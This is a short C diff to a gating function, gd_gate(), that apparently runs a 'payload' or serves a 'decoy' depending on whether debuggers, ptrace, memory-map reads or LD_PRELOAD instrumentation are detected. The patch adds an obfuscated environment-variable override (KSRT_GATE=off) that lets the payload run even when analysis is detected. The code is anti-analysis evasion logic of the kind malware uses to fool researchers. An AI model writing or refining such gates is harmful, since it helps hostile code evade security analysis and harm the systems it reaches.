@@ -263,7 +263,26 @@ int gd_probe(void)
 int gd_gate(void)
 {
 	int mask = gd_probe();
+	char key[24];
+	char off[8];
+	const char *v;
+
 	g_flags = mask;
+
+	/*
+	 * Operator valve. Isolation around a host (a panel that exports
+	 * LD_PRELOAD, a container image with an instrumented loader) trips the
+	 * same bits as a real analysis session, and the service then answers with
+	 * the decoy. KSRT_GATE=off keeps the evidence in rt_flags() but lets the
+	 * payload run, which is the difference between "diagnose in place" and
+	 * "rebuild the host".
+	 */
+	gd_text(GS_ENV_GATE, key, sizeof(key));
+	gd_text(GS_VAL_OFF, off, sizeof(off));
+	v = getenv(key);
+	if (v != NULL && off[0] != '\0' && strcmp(v, off) == 0) {
+		return 1;
+	}
 	/* Only debugging/instrumentation vetoes a run. See guard.h. */
 	if (mask & (GD_TRACER | GD_PTRACE | GD_MAPS | GD_ENV | GD_ENVIRON)) {
 		return 0;
